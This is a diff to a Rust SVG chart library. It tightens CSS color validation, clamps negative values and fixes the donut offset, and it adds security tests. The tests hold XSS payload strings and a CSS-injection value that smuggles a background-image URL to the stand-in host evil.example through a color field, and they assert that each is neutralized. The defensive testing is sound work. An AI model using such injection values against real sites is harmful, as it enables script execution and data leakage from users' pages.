@@ -26,9 +26,15 @@ fn sanitize_value(v: f64) -> f64 {
     }
 }
 
+fn sanitize_non_negative(v: f64) -> f64 {
+    sanitize_value(v).max(0.0)
+}
+
 fn format_number(v: f64) -> String {
     let clean = sanitize_value(v);
-    if (clean - clean.round()).abs() < 1e-9 {
+    if clean.abs() < 1e-9 {
+        "0".to_string()
+    } else if (clean - clean.round()).abs() < 1e-9 {
         format!("{:.0}", clean)
     } else {
         let s = format!("{clean:.2}");
@@ -36,9 +42,37 @@ fn format_number(v: f64) -> String {
     }
 }
 
+fn is_valid_css_var(s: &str) -> bool {
+    let Some(inner) = s
+        .strip_prefix("var(--av-")
+        .and_then(|rest| rest.strip_suffix(')'))
+    else {
+        return false;
+    };
+    !inner.is_empty()
+        && inner
+            .bytes()
+            .all(|b| b.is_ascii_lowercase() || b.is_ascii_digit() || b == b'-')
+}
+
+fn is_valid_hex_color(s: &str) -> bool {
+    let Some(hex) = s.strip_prefix('#') else {
+        return false;
+    };
+    matches!(hex.len(), 3 | 4 | 6 | 8) && hex.bytes().all(|b| b.is_ascii_hexdigit())
+}
+
+fn is_valid_named_color(s: &str) -> bool {
+    !s.is_empty() && s.bytes().all(|b| b.is_ascii_alphabetic())
+}
+
+fn is_valid_css_color(s: &str) -> bool {
+    is_valid_css_var(s) || is_valid_hex_color(s) || is_valid_named_color(s)
+}
+
 fn resolve_color(color: Option<&str>, index: usize) -> String {
     match color {
-        Some(c) if !c.trim().is_empty() => escape_html(c.trim()),
+        Some(c) if is_valid_css_color(c) => c.to_string(),
         _ => default_token(index).to_string(),
     }
 }
@@ -154,7 +188,7 @@ impl BarChart {
         let max_val = self
             .data
             .iter()
-            .map(|d| sanitize_value(d.value).max(0.0))
+            .map(|d| sanitize_non_negative(d.value))
             .fold(0.0_f64, f64::max)
             .max(1.0);
 
@@ -169,7 +203,7 @@ impl BarChart {
         let mut legend_items = String::new();
 
         for (i, datum) in self.data.iter().enumerate() {
-            let val = sanitize_value(datum.value).max(0.0);
+            let val = sanitize_non_negative(datum.value);
             let bar_h = (val / max_val) * plot_h;
             let x = pad_left + slot_w * (i as f64) + (slot_w - bar_w) / 2.0;
             let y = pad_top + plot_h - bar_h;
@@ -257,7 +291,7 @@ impl LineChart {
         let max_val = self
             .data
             .iter()
-            .map(|d| sanitize_value(d.value).max(0.0))
+            .map(|d| sanitize_non_negative(d.value))
             .fold(0.0_f64, f64::max)
             .max(1.0);
 
@@ -272,7 +306,7 @@ impl LineChart {
         let mut legend_items = String::new();
 
         for (i, datum) in self.data.iter().enumerate() {
-            let val = sanitize_value(datum.value).max(0.0);
+            let val = sanitize_non_negative(datum.value);
             let x = if n == 1 {
                 pad_left + plot_w / 2.0
             } else {
@@ -361,7 +395,7 @@ impl DonutChart {
         let total: f64 = self
             .data
             .iter()
-            .map(|d| sanitize_value(d.value).max(0.0))
+            .map(|d| sanitize_non_negative(d.value))
             .sum();
 
         if self.data.is_empty() || total <= 0.0 {
@@ -377,7 +411,7 @@ impl DonutChart {
         let mut legend_items = String::new();
 
         for (i, datum) in self.data.iter().enumerate() {
-            let val = sanitize_value(datum.value).max(0.0);
+            let val = sanitize_non_negative(datum.value);
             let frac = val / total;
             let seg_len = frac * circumference;
             let pct = frac * 100.0;
@@ -385,10 +419,10 @@ impl DonutChart {
             let label_esc = escape_html(&datum.label);
             let val_str = format_number(val);
             let pct_str = format!("{pct:.0}%");
+            let dash_offset = if offset == 0.0 { 0.0 } else { -offset };
 
             slices_svg.push_str(&format!(
-                "<circle class=\"av-chart__slice\" cx=\"100\" cy=\"100\" r=\"{radius:.1}\" fill=\"none\" stroke=\"{fill}\" stroke-width=\"22\" stroke-dasharray=\"{seg_len:.2} {circumference:.2}\" stroke-dashoffset=\"{:.2}\" transform=\"rotate(-90 100 100)\"><title>{label_esc}: {val_str}{unit_esc} ({pct_str})</title></circle>",
-                -offset
+                "<circle class=\"av-chart__slice\" cx=\"100\" cy=\"100\" r=\"{radius:.1}\" fill=\"none\" stroke=\"{fill}\" stroke-width=\"22\" stroke-dasharray=\"{seg_len:.2} {circumference:.2}\" stroke-dashoffset=\"{dash_offset:.2}\" transform=\"rotate(-90 100 100)\"><title>{label_esc}: {val_str}{unit_esc} ({pct_str})</title></circle>",
             ));
             offset += seg_len;
 
@@ -467,13 +501,19 @@ mod tests {
         assert!(!bar.contains("<b>Title</b>"));
         assert!(!bar.contains("<img src=x"));
         assert!(bar.contains("&lt;script&gt;alert(1)&lt;/script&gt;"));
-        assert!(bar.contains("&quot; onload=&quot;alert(1)"));
+        assert!(!bar.contains("onload="));
+        assert!(!bar.contains("&quot;"));
+        assert!(bar.contains("fill=\"var(--av-primary)\""));
 
         let line = LineChart::new("<script>x</script>", malicious.clone())
             .description("<svg/onload=alert(1)>")
+            .stroke_token("red; behavior: url(x)")
             .render();
         assert!(!line.contains("<script>"));
         assert!(!line.contains("<svg/onload"));
+        assert!(!line.contains("behavior:"));
+        assert!(!line.contains("&quot; onload="));
+        assert!(line.contains("stroke=\"var(--av-primary)\""));
 
         let donut = DonutChart::new("<script>d</script>", malicious)
             .description("<iframe src=x>")
@@ -482,7 +522,86 @@ mod tests {
         assert!(!donut.contains("<script>"));
         assert!(!donut.contains("<iframe"));
         assert!(!donut.contains("<em>sum</em>"));
+        assert!(!donut.contains("&quot; onload="));
         assert!(donut.contains("&lt;em&gt;sum&lt;/em&gt;"));
+    }
+
+    #[test]
+    fn neutralizes_css_injection_and_allows_safe_colors() {
+        let payload = "red; background-image: url(https://evil.example/leak)";
+        let bar = BarChart::new(
+            "Injection Test",
+            vec![
+                ChartDatum::new("Evil", 10.0).color(payload),
+                ChartDatum::new("Var", 20.0).color("var(--av-success)"),
+                ChartDatum::new("Hex3", 30.0).color("#0af"),
+                ChartDatum::new("Hex8", 40.0).color("#112233cc"),
+                ChartDatum::new("Named", 50.0).color("rebeccapurple"),
+                ChartDatum::new("BadVar", 60.0).color("var(--av-)"),
+                ChartDatum::new("BadFn", 70.0).color("rgb(1, 2, 3)"),
+                ChartDatum::new("BadSpace", 80.0).color(" red "),
+            ],
+        )
+        .render();
+
+        assert!(!bar.contains("evil.example"));
+        assert!(!bar.contains("background-image"));
+        assert!(!bar.contains("rgb("));
+        assert!(bar.contains("style=\"background-color: var(--av-primary);\""));
+        assert!(bar.contains("style=\"background-color: var(--av-success);\""));
+        assert!(bar.contains("style=\"background-color: #0af;\""));
+        assert!(bar.contains("style=\"background-color: #112233cc;\""));
+        assert!(bar.contains("style=\"background-color: rebeccapurple;\""));
+        // BadVar (index 5 -> slot 0), BadFn (index 6 -> slot 1), BadSpace (index 7 -> slot 2)
+        assert!(bar.contains("style=\"background-color: var(--av-accent);\""));
+
+        let line = LineChart::new(
+            "Line Injection",
+            vec![ChartDatum::new("Evil", 10.0).color(payload)],
+        )
+        .stroke_token(payload)
+        .render();
+        assert!(!line.contains("evil.example"));
+        assert!(!line.contains("background-image"));
+        assert!(line.contains("style=\"background-color: var(--av-primary);\""));
+
+        let donut = DonutChart::new(
+            "Donut Injection",
+            vec![ChartDatum::new("Evil", 10.0).color(payload)],
+        )
+        .render();
+        assert!(!donut.contains("evil.example"));
+        assert!(!donut.contains("background-image"));
+        assert!(donut.contains("style=\"background-color: var(--av-primary);\""));
+    }
+
+    #[test]
+    fn clamps_negative_values_consistently_across_geometry_and_labels() {
+        let data = vec![
+            ChartDatum::new("Neg", -25.0),
+            ChartDatum::new("NegZero", -0.0),
+            ChartDatum::new("Pos", 50.0),
+        ];
+
+        let bar = BarChart::new("Signed Bar", data.clone()).render();
+        assert!(bar.contains("height=\"0.0\""));
+        assert!(bar.contains("<title>Neg: 0</title>"));
+        assert!(bar.contains("<title>NegZero: 0</title>"));
+        assert!(bar.contains("<title>Pos: 50</title>"));
+        assert!(!bar.contains("-25"));
+        assert!(!bar.contains("-0"));
+
+        let line = LineChart::new("Signed Line", data.clone()).render();
+        assert!(line.contains("<title>Neg: 0</title>"));
+        assert!(line.contains("<title>Pos: 50</title>"));
+        assert!(!line.contains("-25"));
+        assert!(!line.contains("-0"));
+
+        let donut = DonutChart::new("Signed Donut", data).render();
+        assert!(donut.contains("<title>Neg: 0 (0%)</title>"));
+        assert!(donut.contains("<title>Pos: 50 (100%)</title>"));
+        assert!(!donut.contains("-25"));
+        assert!(!donut.contains("-0"));
     }
 
     #[test]
